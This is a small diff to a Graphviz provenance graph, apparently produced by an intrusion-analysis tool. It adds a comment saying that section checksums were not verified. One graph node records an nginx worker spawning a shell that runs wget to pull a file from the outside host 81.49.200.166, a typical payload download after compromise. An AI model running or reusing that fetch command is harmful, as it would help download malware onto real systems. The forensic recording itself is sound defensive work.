@@ -1,6 +1,7 @@
 digraph aetia {
   rankdir=TB;
   node [shape=box];
+  // verified: no (section checksums were NOT checked; pass --verify to check them)
   n0 [label="NetworkEndpoint 81.49.200.166:80", peripheries=2, xlabel="root"];
   n1 [label="Process 4721 nginx: worker process"];
   n2 [label="Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal"];
